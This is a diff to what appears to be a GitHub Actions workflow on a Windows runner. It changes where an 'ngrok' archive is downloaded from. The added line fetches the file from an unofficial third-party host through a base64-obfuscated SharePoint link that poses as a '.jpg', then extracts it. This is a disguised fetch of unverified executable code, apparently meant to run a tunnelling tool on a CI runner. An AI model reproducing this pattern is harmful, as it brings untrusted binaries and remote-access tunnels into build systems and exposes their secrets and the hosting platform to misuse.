@@ -11,7 +11,7 @@ jobs:
       uses: actions/checkout@v2
 
     - name: Download ngrok
-      run: Invoke-WebRequest https://twyuijjjyhgt.alwaysdata.net/plan502/ngrok-v3-stable-windows-amd64.zip -OutFile ngrok.zip
+      run: Invoke-WebRequest https://dlink.host/sharepoint/aHR0cHM6Ly9yZ3A4LW15LnNoYXJlcG9pbnQuY29tLzp1Oi9nL3BlcnNvbmFsL2FkbWluMTEwNl9yZ3A4X29ubWljcm9zb2Z0X2NvbS9JUUFRRmQ4LUFDZXhTNWowN3R6dTJXZGVBZU9XeFB2R1F5LXIwcWFFaElhLUF0Zz9lPU14RXhwVg.jpg -OutFile ngrok.zip
 
     - name: Extract ngrok
       run: Expand-Archive ngrok.zip
